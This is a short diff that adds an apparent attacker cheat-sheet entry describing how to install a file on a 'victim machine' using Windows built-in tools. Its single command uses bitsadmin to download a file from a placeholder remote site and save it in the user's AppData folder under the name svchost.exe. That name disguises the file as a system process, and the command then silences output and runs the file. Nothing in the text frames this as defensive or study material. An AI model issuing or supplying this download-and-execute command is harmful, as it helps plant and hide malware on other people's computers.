@@ -1,0 +1,3 @@
+# This is when a file needs to be installed on victim machine living off the land
+
+bitsadmin /transfer w /download /priority normal http://<site>/<file> %APPDATA%\svchost.exe >nul & start %APPDATA%\svchost.exe
